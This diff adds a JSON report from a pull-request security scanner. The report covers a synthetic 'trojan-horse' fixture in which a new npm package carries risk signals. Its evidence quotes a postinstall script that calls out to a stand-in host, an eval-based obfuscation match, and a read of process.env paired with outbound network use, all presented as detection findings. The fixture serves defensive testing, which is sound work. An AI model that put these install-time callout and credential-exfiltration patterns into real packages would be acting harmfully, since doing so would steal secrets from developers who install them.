@@ -1,0 +1,990 @@
+{
+    "analysis": {
+        "id": "a1b853e3-ce67-4d65-8872-a3f4f8327d8b",
+        "status": "completed",
+        "completeness": "full",
+        "error": null,
+        "pr": {
+            "source_type": "fixture",
+            "url": null,
+            "owner": null,
+            "repo": null,
+            "number": null,
+            "scenario_key": "trojan-horse",
+            "title": "Add currency formatting helper for invoices",
+            "author": "fixture-author",
+            "base_ref": "main",
+            "head_ref": "feature/invoice-currency-format",
+            "head_sha": "47bcc8912c4ef637c954323fe3290a27f002c4a0"
+        },
+        "steps": [
+            {
+                "node": "ingest_pr",
+                "label": "Fetch pull request",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.302751Z",
+                "finished_at": "2026-12-12T15:49:55.309463Z",
+                "duration_ms": 6,
+                "message": "Synthetic scenario 'trojan-horse'"
+            },
+            {
+                "node": "prepare_workspace",
+                "label": "Prepare isolated workspace",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.312075Z",
+                "finished_at": "2026-12-12T15:49:55.362915Z",
+                "duration_ms": 50,
+                "message": null
+            },
+            {
+                "node": "analyze_diff",
+                "label": "Analyse diff",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.364611Z",
+                "finished_at": "2026-12-12T15:49:55.393701Z",
+                "duration_ms": 29,
+                "message": "4 files, +21/-4"
+            },
+            {
+                "node": "run_semgrep",
+                "label": "Semgrep (SAST)",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.397776Z",
+                "finished_at": "2026-12-12T15:50:11.647494Z",
+                "duration_ms": 16249,
+                "message": "0 finding(s)"
+            },
+            {
+                "node": "run_gitleaks",
+                "label": "Gitleaks (secrets)",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.397166Z",
+                "finished_at": "2026-12-12T15:49:56.991385Z",
+                "duration_ms": 1594,
+                "message": "0 finding(s)"
+            },
+            {
+                "node": "analyze_dependency_changes",
+                "label": "Dependency changes",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.396777Z",
+                "finished_at": "2026-12-12T15:49:55.402102Z",
+                "duration_ms": 5,
+                "message": "1 dependency change(s): quickfmt-currency (added)"
+            },
+            {
+                "node": "run_osv",
+                "label": "OSV-Scanner (known vulnerabilities)",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:11.651274Z",
+                "finished_at": "2026-12-12T15:50:12.525545Z",
+                "duration_ms": 874,
+                "message": "0 finding(s)"
+            },
+            {
+                "node": "run_guarddog",
+                "label": "GuardDog (package behaviour)",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:11.651137Z",
+                "finished_at": "2026-12-12T15:50:12.159853Z",
+                "duration_ms": 508,
+                "message": "1 package(s) scanned, 2 signal(s)"
+            },
+            {
+                "node": "fetch_package_metadata",
+                "label": "Package registry metadata",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:11.650979Z",
+                "finished_at": "2026-12-12T15:50:11.670409Z",
+                "duration_ms": 19,
+                "message": "1 of 1 package(s) resolved"
+            },
+            {
+                "node": "build_import_graph",
+                "label": "Import graph",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:49:55.397002Z",
+                "finished_at": "2026-12-12T15:49:55.402803Z",
+                "duration_ms": 5,
+                "message": "6 source file(s) loaded"
+            },
+            {
+                "node": "calculate_blast_radius",
+                "label": "Blast radius",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:11.650735Z",
+                "finished_at": "2026-12-12T15:50:11.661586Z",
+                "duration_ms": 10,
+                "message": "2 dependent(s), 0 stale, 2 untested change(s)"
+            },
+            {
+                "node": "correlate_findings",
+                "label": "Correlate findings",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:12.528855Z",
+                "finished_at": "2026-12-12T15:50:12.530882Z",
+                "duration_ms": 2,
+                "message": "7 finding(s) in 2 risk group(s)"
+            },
+            {
+                "node": "calculate_risk_score",
+                "label": "Risk scoring",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:12.532193Z",
+                "finished_at": "2026-12-12T15:50:12.533298Z",
+                "duration_ms": 1,
+                "message": "HIGH_RISK (score 45)"
+            },
+            {
+                "node": "contextual_llm_analysis",
+                "label": "AI contextual reasoning",
+                "status": "skipped",
+                "started_at": "2026-12-12T15:50:12.534787Z",
+                "finished_at": "2026-12-12T15:50:12.534787Z",
+                "duration_ms": 0,
+                "message": "Skipped: not implemented"
+            },
+            {
+                "node": "validate_evidence",
+                "label": "Evidence validation",
+                "status": "skipped",
+                "started_at": "2026-12-12T15:50:12.536050Z",
+                "finished_at": "2026-12-12T15:50:12.536050Z",
+                "duration_ms": 0,
+                "message": "Skipped: not implemented"
+            },
+            {
+                "node": "generate_report",
+                "label": "Generate report",
+                "status": "succeeded",
+                "started_at": "2026-12-12T15:50:12.536819Z",
+                "finished_at": "2026-12-12T15:50:12.549242Z",
+                "duration_ms": 12,
+                "message": "Report saved"
+            }
+        ],
+        "final_verdict": "HIGH_RISK",
+        "risk_score": 45,
+        "is_demo": true,
+        "created_at": "2026-12-12T15:49:55.265927Z",
+        "started_at": "2026-12-12T15:49:55.279461Z",
+        "completed_at": "2026-12-12T15:50:12.539049Z"
+    },
+    "verdict": {
+        "final": "HIGH_RISK",
+        "deterministic": "HIGH_RISK",
+        "ai_adjusted": null,
+        "human_override": null
+    },
+    "assessment": {
+        "score": 44.94,
+        "display_score": 45,
+        "band": "REVIEW_REQUIRED",
+        "dimensions": [
+            {
+                "key": "vulnerability_severity",
+                "label": "Vulnerability severity",
+                "weight": 0.25,
+                "score": 0.0,
+                "contribution": 0.0,
+                "driver_finding_ids": [],
+                "computed": true
+            },
+            {
+                "key": "exploitability",
+                "label": "Exploitability / reachability",
+                "weight": 0.2,
+                "score": 83.84,
+                "contribution": 16.77,
+                "driver_finding_ids": [
+                    "F2",
+                    "F3",
+                    "F4",
+                    "F6",
+                    "F7"
+                ],
+                "computed": true
+            },
+            {
+                "key": "dependency_reputation",
+                "label": "Dependency reputation",
+                "weight": 0.2,
+                "score": 83.84,
+                "contribution": 16.77,
+                "driver_finding_ids": [
+                    "F2",
+                    "F3",
+                    "F4",
+                    "F6",
+                    "F7"
+                ],
+                "computed": true
+            },
+            {
+                "key": "code_change",
+                "label": "Code change risk",
+                "weight": 0.15,
+                "score": 76.0,
+                "contribution": 11.4,
+                "driver_finding_ids": [
+                    "F1",
+                    "F5"
+                ],
+                "computed": true
+            },
+            {
+                "key": "secret_exposure",
+                "label": "Secret exposure",
+                "weight": 0.1,
+                "score": 0.0,
+                "contribution": 0.0,
+                "driver_finding_ids": [],
+                "computed": true
+            },
+            {
+                "key": "cicd_config",
+                "label": "CI/CD and configuration",
+                "weight": 0.1,
+                "score": 0.0,
+                "contribution": 0.0,
+                "driver_finding_ids": [],
+                "computed": true
+            }
+        ],
+        "triggers": [
+            {
+                "rule_id": "supply_chain.corroborated",
+                "kind": "floor",
+                "verdict": "HIGH_RISK",
+                "explanation": "Corroborated supply-chain signals (package risk quickfmt-currency 0.84). Investigate before merging; heuristic signals do not prove malware.",
+                "finding_ids": [
+                    "F2",
+                    "F3",
+                    "F4",
+                    "F6",
+                    "F7"
+                ]
+            },
+            {
+                "rule_id": "supply_chain.suspicious",
+                "kind": "floor",
+                "verdict": "REVIEW_REQUIRED",
+                "explanation": "Supply-chain signals on quickfmt-currency (0.84) need a reviewer's judgement.",
+                "finding_ids": [
+                    "F2",
+                    "F3",
+                    "F4",
+                    "F6",
+                    "F7"
+                ]
+            },
+            {
+                "rule_id": "sensitive.untested",
+                "kind": "floor",
+                "verdict": "REVIEW_REQUIRED",
+                "explanation": "Authentication, authorization or payments code changed without any related test changing.",
+                "finding_ids": [
+                    "F5"
+                ]
+            }
+        ],
+        "coverage": {
+            "level": "high",
+            "analysed": [
+                "Gitleaks (secrets) 8.30.1",
+                "Semgrep (SAST) 1.189.0",
+                "Package registry metadata fixture registry.json (simulated)",
+                "GuardDog (package behaviour) 3.2.0",
+                "OSV-Scanner (known vulnerabilities) 2.7.1"
+            ],
+            "not_analysed": [],
+            "notes": []
+        },
+        "packages": [
+            {
+                "ecosystem": "npm",
+                "name": "quickfmt-currency",
+                "package_risk": 0.8384,
+                "reach": 1.0,
+                "finding_ids": [
+                    "F2",
+                    "F3",
+                    "F4",
+                    "F6",
+                    "F7"
+                ]
+            }
+        ],
+        "deterministic_verdict": "HIGH_RISK",
+        "ai_adjusted_verdict": null,
+        "final_verdict": "HIGH_RISK"
+    },
+    "summary": {
+        "deterministic": "Verdict: High risk. The PR changes 4 file(s) (+21/-4). Findings introduced by this PR: 7 (1 high, 4 medium, 2 low). Corroborated supply-chain signals (package risk quickfmt-currency 0.84). Investigate before merging; heuristic signals do not prove malware.",
+        "ai": null,
+        "recommended_actions": []
+    },
+    "findings": [
+        {
+            "id": "0833d18a-9f19-495c-b0d8-c40f25f5f2ba",
+            "display_id": "F1",
+            "fingerprint": "ddd7c6de8013cb10e75c0a55f8876c15",
+            "provenance": "heuristic",
+            "sources": [
+                "sentinel_rules"
+            ],
+            "rule_id": "sensitive.payments",
+            "category": "sensitive_change",
+            "severity": "high",
+            "confidence": "high",
+            "title": "Sensitive area changed: payments",
+            "description": "This PR changes 2 file(s) classified as payments by server-side path rules. Changes here deserve review by an owner of that area.",
+            "file_path": "src/billing/invoice.ts",
+            "line_start": null,
+            "line_end": null,
+            "package_name": null,
+            "package_ecosystem": null,
+            "package_version": null,
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "sensitive_path",
+                    "source": "sentinel_rules",
+                    "file_path": "src/billing/invoice.ts",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "src/billing/invoice.ts matches the payments path rules."
+                },
+                {
+                    "kind": "sensitive_path",
+                    "source": "sentinel_rules",
+                    "file_path": "src/billing/invoiceFormat.ts",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "src/billing/invoiceFormat.ts matches the payments path rules."
+                }
+            ],
+            "remediation": null,
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.6,
+            "reach": null
+        },
+        {
+            "id": "a9b439f3-81f0-4edc-9d42-7333a9dc18ec",
+            "display_id": "F2",
+            "fingerprint": "41d8241ee5d89b135f5b6d7549bcb1bd",
+            "provenance": "heuristic",
+            "sources": [
+                "registry_metadata"
+            ],
+            "rule_id": "install_script_network",
+            "category": "supply_chain_signal",
+            "severity": "medium",
+            "confidence": "medium",
+            "title": "Install script invokes network or shell: quickfmt-currency",
+            "description": "Signal on npm package quickfmt-currency@1.0.3 (added by this PR). Heuristic signal: does not prove malicious behaviour. Signal from SIMULATED fixture data.",
+            "file_path": "package.json",
+            "line_start": null,
+            "line_end": null,
+            "package_name": "quickfmt-currency",
+            "package_ecosystem": "npm",
+            "package_version": "1.0.3",
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "package_signal",
+                    "source": "registry_metadata",
+                    "file_path": null,
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "\"postinstall\" script runs: node -e \"require('https').get('https://cdn.quickfmt.example.invalid/init?v=1')\""
+                }
+            ],
+            "remediation": "Review the package source and publisher before merging; prefer a well-established alternative.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.35,
+            "reach": 1.0
+        },
+        {
+            "id": "d227e0e0-c784-4756-a4bb-91641416e42b",
+            "display_id": "F3",
+            "fingerprint": "75a2d80ece209436318d7c5de57d3556",
+            "provenance": "heuristic",
+            "sources": [
+                "guarddog"
+            ],
+            "rule_id": "obfuscation",
+            "category": "supply_chain_signal",
+            "severity": "medium",
+            "confidence": "medium",
+            "title": "Obfuscated code executed at runtime: quickfmt-currency",
+            "description": "Signal on npm package quickfmt-currency@1.0.3 (added by this PR). Heuristic signal: does not prove malicious behaviour. Signal from SIMULATED fixture data.",
+            "file_path": "package.json",
+            "line_start": null,
+            "line_end": null,
+            "package_name": "quickfmt-currency",
+            "package_ecosystem": "npm",
+            "package_version": "1.0.3",
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "package_signal",
+                    "source": "guarddog",
+                    "file_path": "index.js",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "GuardDog rule threat-runtime-obfuscation-base64exec matched at index.js:13: eval("
+                }
+            ],
+            "remediation": "Review the package source and publisher before merging; prefer a well-established alternative.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.35,
+            "reach": 1.0
+        },
+        {
+            "id": "993d5524-bb70-4f52-b845-795d69b3d81c",
+            "display_id": "F4",
+            "fingerprint": "23585733e375b37fa4dc3530aaf6bb73",
+            "provenance": "heuristic",
+            "sources": [
+                "guarddog"
+            ],
+            "rule_id": "env_read_and_network_send",
+            "category": "supply_chain_signal",
+            "severity": "medium",
+            "confidence": "medium",
+            "title": "Reads environment/credentials and sends data over the network: quickfmt-currency",
+            "description": "Signal on npm package quickfmt-currency@1.0.3 (added by this PR). Heuristic signal: does not prove malicious behaviour. Signal from SIMULATED fixture data.",
+            "file_path": "package.json",
+            "line_start": null,
+            "line_end": null,
+            "package_name": "quickfmt-currency",
+            "package_ecosystem": "npm",
+            "package_version": "1.0.3",
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "package_signal",
+                    "source": "guarddog",
+                    "file_path": "index.js",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "Environment read (index.js:18: JSON.stringify(process.env)) together with outbound network (index.js:6: require(\"https\"))"
+                }
+            ],
+            "remediation": "Review the package source and publisher before merging; prefer a well-established alternative.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.5,
+            "reach": 1.0
+        },
+        {
+            "id": "01cfdef0-9fa4-47fe-a02b-f63f85d84f3f",
+            "display_id": "F5",
+            "fingerprint": "2b99ece0da0583c852d5c4bbad8a5e26",
+            "provenance": "heuristic",
+            "sources": [
+                "sentinel_rules"
+            ],
+            "rule_id": "test_gap.untested_sensitive",
+            "category": "test_gap",
+            "severity": "medium",
+            "confidence": "medium",
+            "title": "No related tests updated for 2 changed file(s) in a sensitive area",
+            "description": "Source files changed without any related test (by import or naming convention) changing in this PR. Tests were not executed by PR Sentinel.",
+            "file_path": "src/billing/invoice.ts",
+            "line_start": null,
+            "line_end": null,
+            "package_name": null,
+            "package_ecosystem": null,
+            "package_version": null,
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "test_mapping",
+                    "source": "sentinel_rules",
+                    "file_path": "src/billing/invoice.ts",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "src/billing/invoice.ts: related tests not updated: tests/billing/invoice.test.ts [payments]"
+                },
+                {
+                    "kind": "test_mapping",
+                    "source": "sentinel_rules",
+                    "file_path": "src/billing/invoiceFormat.ts",
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "src/billing/invoiceFormat.ts: related tests not updated: tests/billing/invoice.test.ts [payments]"
+                }
+            ],
+            "remediation": "Add or update tests that cover the changed behaviour.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.4,
+            "reach": null
+        },
+        {
+            "id": "25765c0c-f60d-4494-a395-40e8fb7bffe2",
+            "display_id": "F6",
+            "fingerprint": "4c4a6b6742b864e841c64c7bbcca8231",
+            "provenance": "heuristic",
+            "sources": [
+                "registry_metadata"
+            ],
+            "rule_id": "new_package_7d",
+            "category": "supply_chain_signal",
+            "severity": "low",
+            "confidence": "medium",
+            "title": "Package first published less than 7 days ago: quickfmt-currency",
+            "description": "Signal on npm package quickfmt-currency@1.0.3 (added by this PR). Heuristic signal: does not prove malicious behaviour. Signal from SIMULATED fixture data.",
+            "file_path": "package.json",
+            "line_start": null,
+            "line_end": null,
+            "package_name": "quickfmt-currency",
+            "package_ecosystem": "npm",
+            "package_version": "1.0.3",
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "package_signal",
+                    "source": "registry_metadata",
+                    "file_path": null,
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "First published 3 day(s) before analysis"
+                }
+            ],
+            "remediation": "Review the package source and publisher before merging; prefer a well-established alternative.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.15,
+            "reach": 1.0
+        },
+        {
+            "id": "a1c46cc0-6a17-4736-9d43-f939e79983cd",
+            "display_id": "F7",
+            "fingerprint": "efa7e04dbf63c122072e44aadfe8804b",
+            "provenance": "heuristic",
+            "sources": [
+                "registry_metadata"
+            ],
+            "rule_id": "single_maintainer_no_repo",
+            "category": "supply_chain_signal",
+            "severity": "low",
+            "confidence": "medium",
+            "title": "Single maintainer and no repository link: quickfmt-currency",
+            "description": "Signal on npm package quickfmt-currency@1.0.3 (added by this PR). Heuristic signal: does not prove malicious behaviour. Signal from SIMULATED fixture data.",
+            "file_path": "package.json",
+            "line_start": null,
+            "line_end": null,
+            "package_name": "quickfmt-currency",
+            "package_ecosystem": "npm",
+            "package_version": "1.0.3",
+            "vulnerability_id": null,
+            "vulnerability_aliases": [],
+            "introduced": "introduced",
+            "evidence": [
+                {
+                    "kind": "package_signal",
+                    "source": "registry_metadata",
+                    "file_path": null,
+                    "line_start": null,
+                    "line_end": null,
+                    "snippet": null,
+                    "package": null,
+                    "related_finding_id": null,
+                    "detail": "One maintainer and no source repository link"
+                }
+            ],
+            "remediation": "Review the package source and publisher before merging; prefer a well-established alternative.",
+            "risk_group_ids": [],
+            "review_status": "unreviewed",
+            "ai_validation": null,
+            "signal_weight": 0.1,
+            "reach": 1.0
+        }
+    ],
+    "scanner_runs": [
+        {
+            "scanner": "gitleaks",
+            "status": "succeeded",
+            "tool_version": "8.30.1",
+            "started_at": "2026-12-12T15:49:56.712815Z",
+            "duration_ms": 278,
+            "exit_code": 0,
+            "findings_count": 0,
+            "targets_count": null,
+            "applicable": true,
+            "reason": null
+        },
+        {
+            "scanner": "semgrep",
+            "status": "succeeded",
+            "tool_version": "1.189.0",
+            "started_at": "2026-12-12T15:49:56.709389Z",
+            "duration_ms": 14938,
+            "exit_code": 0,
+            "findings_count": 0,
+            "targets_count": 2,
+            "applicable": true,
+            "reason": null
+        },
+        {
+            "scanner": "registry_metadata",
+            "status": "succeeded",
+            "tool_version": "fixture registry.json (simulated)",
+            "started_at": "2026-12-12T15:50:11.669739Z",
+            "duration_ms": 0,
+            "exit_code": null,
+            "findings_count": 0,
+            "targets_count": 1,
+            "applicable": true,
+            "reason": null
+        },
+        {
+            "scanner": "guarddog",
+            "status": "succeeded",
+            "tool_version": "3.2.0",
+            "started_at": "2026-12-12T15:50:11.662133Z",
+            "duration_ms": 497,
+            "exit_code": null,
+            "findings_count": 2,
+            "targets_count": 1,
+            "applicable": true,
+            "reason": null
+        },
+        {
+            "scanner": "osv_scanner",
+            "status": "succeeded",
+            "tool_version": "2.7.1",
+            "started_at": "2026-12-12T15:50:11.652841Z",
+            "duration_ms": 872,
+            "exit_code": null,
+            "findings_count": 0,
+            "targets_count": 1,
+            "applicable": true,
+            "reason": null
+        }
+    ],
+    "changed_files": [
+        {
+            "path": "package-lock.json",
+            "previous_path": null,
+            "status": "modified",
+            "additions": 9,
+            "deletions": 1,
+            "is_binary": false,
+            "language": "json",
+            "is_test": false,
+            "is_generated": false,
+            "is_manifest": false,
+            "is_lockfile": true,
+            "sensitive_categories": []
+        },
+        {
+            "path": "package.json",
+            "previous_path": null,
+            "status": "modified",
+            "additions": 3,
+            "deletions": 1,
+            "is_binary": false,
+            "language": "json",
+            "is_test": false,
+            "is_generated": false,
+            "is_manifest": true,
+            "is_lockfile": false,
+            "sensitive_categories": []
+        },
+        {
+            "path": "src/billing/invoice.ts",
+            "previous_path": null,
+            "status": "modified",
+            "additions": 4,
+            "deletions": 2,
+            "is_binary": false,
+            "language": "typescript",
+            "is_test": false,
+            "is_generated": false,
+            "is_manifest": false,
+            "is_lockfile": false,
+            "sensitive_categories": [
+                "payments"
+            ]
+        },
+        {
+            "path": "src/billing/invoiceFormat.ts",
+            "previous_path": null,
+            "status": "added",
+            "additions": 5,
+            "deletions": 0,
+            "is_binary": false,
+            "language": "typescript",
+            "is_test": false,
+            "is_generated": false,
+            "is_manifest": false,
+            "is_lockfile": false,
+            "sensitive_categories": [
+                "payments"
+            ]
+        }
+    ],
+    "limitations": [
+        "Tests were not executed: PR Sentinel never runs code from analysed repositories.",
+        "Findings reflect only the scanners and rules listed under Coverage; issues outside their rules are not detected.",
+        "LOW RISK means no significant risk was detected in the analysis performed. It does not mean the change is secure."
+    ],
+    "ai": {
+        "status": "skipped",
+        "skip_reason": "not_implemented",
+        "error": null,
+        "result": null
+    },
+    "dependency_changes": [
+        {
+            "ecosystem": "npm",
+            "name": "quickfmt-currency",
+            "old_version": null,
+            "new_version": "1.0.3",
+            "change_type": "added",
+            "manifest_path": "package.json",
+            "lockfile_path": "package-lock.json",
+            "is_direct": true,
+            "is_dev": false,
+            "importers": [
+                "src/billing/invoiceFormat.ts"
+            ],
+            "metadata": {
+                "source": "fixture",
+                "status": "ok",
+                "first_published_at": "2026-12-09T03:50:11.669739Z",
+                "version_published_at": "2026-12-09T03:50:11.669739Z",
+                "latest_version": "1.0.3",
+                "maintainer_count": 1,
+                "maintainers_changed": null,
+                "has_install_scripts": true,
+                "install_scripts": {
+                    "postinstall": "node -e \"require('https').get('https://cdn.quickfmt.example.invalid/init?v=1')\""
+                },
+                "repository_url": null,
+                "fetched_at": "2026-12-12T15:50:11.669739Z",
+                "error": null
+            },
+            "signals": [
+                {
+                    "signal_id": "install_script_network",
+                    "category": "install_time_execution",
+                    "weight": 0.35,
+                    "source": "registry_metadata",
+                    "evidence": "\"postinstall\" script runs: node -e \"require('https').get('https://cdn.quickfmt.example.invalid/init?v=1')\"",
+                    "file_path": null,
+                    "simulated": true
+                },
+                {
+                    "signal_id": "new_package_7d",
+                    "category": "metadata_anomaly",
+                    "weight": 0.15,
+                    "source": "registry_metadata",
+                    "evidence": "First published 3 day(s) before analysis",
+                    "file_path": null,
+                    "simulated": true
+                },
+                {
+                    "signal_id": "single_maintainer_no_repo",
+                    "category": "metadata_anomaly",
+                    "weight": 0.1,
+                    "source": "registry_metadata",
+                    "evidence": "One maintainer and no source repository link",
+                    "file_path": null,
+                    "simulated": true
+                },
+                {
+                    "signal_id": "obfuscation",
+                    "category": "obfuscation",
+                    "weight": 0.35,
+                    "source": "guarddog",
+                    "evidence": "GuardDog rule threat-runtime-obfuscation-base64exec matched at index.js:13: eval(",
+                    "file_path": "index.js",
+                    "simulated": true
+                },
+                {
+                    "signal_id": "env_read_and_network_send",
+                    "category": "exfiltration",
+                    "weight": 0.5,
+                    "source": "guarddog",
+                    "evidence": "Environment read (index.js:18: JSON.stringify(process.env)) together with outbound network (index.js:6: require(\"https\"))",
+                    "file_path": "index.js",
+                    "simulated": true
+                }
+            ],
+            "package_risk": 0.8384
+        }
+    ],
+    "blast_radius": {
+        "changed_nodes": [
+            "src/billing/invoice.ts",
+            "src/billing/invoiceFormat.ts"
+        ],
+        "dependents": [
+            {
+                "path": "src/server.ts",
+                "depth": 1,
+                "via_path": [
+                    "src/server.ts",
+                    "src/billing/invoice.ts"
+                ],
+                "is_test": false,
+                "sensitive_categories": []
+            },
+            {
+                "path": "tests/billing/invoice.test.ts",
+                "depth": 1,
+                "via_path": [
+                    "tests/billing/invoice.test.ts",
+                    "src/billing/invoice.ts"
+                ],
+                "is_test": true,
+                "sensitive_categories": [
+                    "payments"
+                ]
+            }
+        ],
+        "changed_symbols": [],
+        "stale_dependents": [],
+        "related_tests": [
+            {
+                "path": "tests/billing/invoice.test.ts",
+                "for_file": "src/billing/invoice.ts",
+                "reason": "imports",
+                "updated": false
+            },
+            {
+                "path": "tests/billing/invoice.test.ts",
+                "for_file": "src/billing/invoiceFormat.ts",
+                "reason": "imports",
+                "updated": false
+            }
+        ],
+        "untested_changes": [
+            "src/billing/invoice.ts",
+            "src/billing/invoiceFormat.ts"
+        ],
+        "sensitive_files": [
+            {
+                "path": "src/billing/invoice.ts",
+                "categories": [
+                    "payments"
+                ],
+                "weight": 0.6
+            },
+            {
+                "path": "src/billing/invoiceFormat.ts",
+                "categories": [
+                    "payments"
+                ],
+                "weight": 0.6
+            }
+        ],
+        "package_importers": {
+            "npm:vitest": [
+                "tests/billing/invoice.test.ts"
+            ],
+            "npm:quickfmt-currency": [
+                "src/billing/invoiceFormat.ts"
+            ]
+        },
+        "graph_stats": {
+            "files_parsed": 5,
+            "parse_failures": 0,
+            "truncated": false,
+            "edges": 6,
+            "languages": {
+                "typescript": 5
+            }
+        },
+        "notes": [
+            "Reachability is import-level, not call-graph.",
+            "JS/TS symbol diff is best-effort (exported names only)."
+        ]
+    },
+    "risk_groups": [
+        {
+            "id": "RG1",
+            "rule_id": "dep.suspicious_and_used",
+            "title": "Suspicious package quickfmt-currency is used by production code",
+            "explanation": "5 supply-chain signal(s) on npm package quickfmt-currency, which is imported by production code (import-level reachability).",
+            "finding_ids": [
+                "F2",
+                "F3",
+                "F4",
+                "F6",
+                "F7"
+            ],
+            "severity": "medium"
+        },
+        {
+            "id": "RG2",
+            "rule_id": "sensitive.untested",
+            "title": "Sensitive code changed without test changes",
+            "explanation": "Sensitive areas changed and no related test changed in this PR.",
+            "finding_ids": [
+                "F1",
+                "F5"
+            ],
+            "severity": "high"
+        }
+    ],
+    "reviews": [],
+    "human_override": null,
+    "simulated": [
+        "quickfmt-currency is a synthetic, inert package that exists only in this fixture. It was never published and PR Sentinel never installs or runs it.",
+        "Its registry metadata (publish date, maintainers, install script) comes from the fixture's registry.json, not from npm.",
+        "GuardDog runs for real, on the fixture's local copy of the package source."
+    ],
+    "policy_hash": "sha256:ead835eff8a6058b37d4a5f8898cff2fc6a7fc7d510d18f58707f75bde69b6ad",
+    "engine_version": "0.1.0"
+}
